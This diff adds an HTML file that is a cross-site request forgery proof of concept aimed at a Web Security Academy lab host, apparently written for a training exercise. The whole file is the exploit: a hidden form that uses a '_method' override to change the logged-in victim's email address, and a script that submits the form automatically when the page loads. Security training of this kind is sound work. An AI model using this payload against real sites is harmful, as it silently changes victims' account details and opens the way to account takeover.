@@ -1,0 +1,12 @@
+<html>
+    <body>
+        <form action="https://0a3300f203fcb01383a42eb3008d000d.web-security-academy.net/my-account/change-email" method="GET" id="csrf-form">
+            <input type="hidden" name="_method" value="POST">
+            <input type="hidden" name="email" value="test2@test.ca">
+        </form>
+
+        <script>
+            document.getElementById("csrf-form").submit();
+        </script>
+    </body>
+</html>
